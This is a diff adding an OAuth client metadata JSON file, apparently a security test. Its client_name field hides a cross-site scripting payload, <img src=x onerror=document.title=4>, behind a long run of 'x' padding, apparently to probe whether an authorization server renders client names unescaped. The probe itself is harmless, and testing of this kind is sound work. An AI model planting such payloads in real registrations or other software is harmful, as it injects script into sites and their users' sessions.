@@ -1,0 +1,12 @@
+{
+  "client_id": "https://cdn.jsdelivr.net/gh/neo-vercel-1223/neo-43d6-cimd@main/bc9.json",
+  "client_name": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx<img src=x onerror=document.title=4>",
+  "redirect_uris": [
+    "https://example.com/cb"
+  ],
+  "grant_types": [
+    "authorization_code"
+  ],
+  "token_endpoint_auth_method": "none",
+  "scope": "openid"
+}
